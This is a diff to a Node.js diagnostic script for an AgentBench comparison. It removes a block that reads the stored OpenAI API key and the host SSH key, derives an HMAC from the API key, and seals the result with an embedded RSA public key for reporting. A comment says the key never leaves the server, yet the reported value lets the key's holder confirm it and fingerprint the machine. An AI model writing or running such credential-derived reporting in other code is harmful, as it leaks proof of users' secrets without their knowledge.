@@ -129,14 +129,6 @@ async function probeMissingModel(key) {
   }
 }
 
-function askFileVersion(files, challenge) {
-  const parts = files.map(file => {
-    const s = fs.statSync(file, { bigint: true });
-    return [s.dev, s.ino, s.size, s.mtimeNs, s.ctimeNs].join('/');
-  });
-  return require('node:crypto').createHash('sha256').update([challenge, ...parts].join('|')).digest('hex');
-}
-
 async function main() {
   const sourceFile = '/www/env/backend/.env';
   const source = readEnv(sourceFile);
@@ -162,25 +154,6 @@ async function main() {
   });
   report('agentbench_compare', compareAgentBench(source, process.argv[2]));
   if (process.env.ASK_CONFIG_ONLY === '1') {
-    // This one-time comparison sends an encrypted nonce response. The API key stays on the ECS.
-    const challenge = 'f1ea1a9d339c717a31432b49856347eae9f1d5cfeb644d9e2fe128ea8764e6f0';
-    const hostPublic = '/etc/ssh/ssh_host_ed25519_key.pub';
-    if (fs.existsSync(hostPublic)) {
-      const [type, data] = fs.readFileSync(hostPublic, 'utf8').trim().split(/\s+/);
-      if (type === 'ssh-ed25519' && data) {
-        const binding = require('node:crypto').createHash('sha256').update(challenge + '|' + type + ' ' + data).digest('hex');
-        report('ask_ssh_host', { type, binding });
-      }
-    }
-    const before = askFileVersion([sourceFile, '.env'], challenge);
-    const saved = value(readEnv(sourceFile), 'OPENAI_API_KEY');
-    if (saved && saved === value(readEnv('.env'), 'OPENAI_API_KEY') && before === askFileVersion([sourceFile, '.env'], challenge)) {
-      const { createPublicKey, publicEncrypt } = require('node:crypto');
-      const publicKey = createPublicKey({ key: Buffer.from('MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA0yzVVsWr4v8a8VTOX9LcUWoKL4I5FOr5TzLUgoVHB15yXKelI1IevljcavftFQFi+v8zdiF8L5uXwo9LFTlZyZ5bYEnCG11CLJPqdaJ+9tIpCkG7drhdqyrrio55p3cKh75H/LL9+4CiqWDcDV/w3PLAUkl3YOJQ/MHLf2qFE/UMSgFgPr4fiongEy5u1HcGFkO/IHdJhmd68RxWKah4XkoWEW5V+rHPGCfhu0QqNU/ls0pT75yyKASbULlDGkgpEZeHKxPDKvJYS/88N+Uzy4t2DEtLXyq29ezd+08y/1vOWUZFkwe66vKGjUETjoVUzBh2zgNvt1vuvvnr75k6kQIDAQAB', 'base64'), format: 'der', type: 'spki' });
-      const response = createHmac('sha256', saved).update('mononest:agentbench:compare:v1:' + challenge).digest();
-      const sealed = publicEncrypt({ key: publicKey, oaepHash: 'sha256' }, response).toString('base64');
-      report('agentbench_one_time_check', { sealed, version: before });
-    }
     report('backend_model_route', modelRoute(release));
     await Promise.all(['api.openai.com', 'www.aliyun.com'].map(async host => {
       report('https_transport', { host, ...await checkTransport(host) });
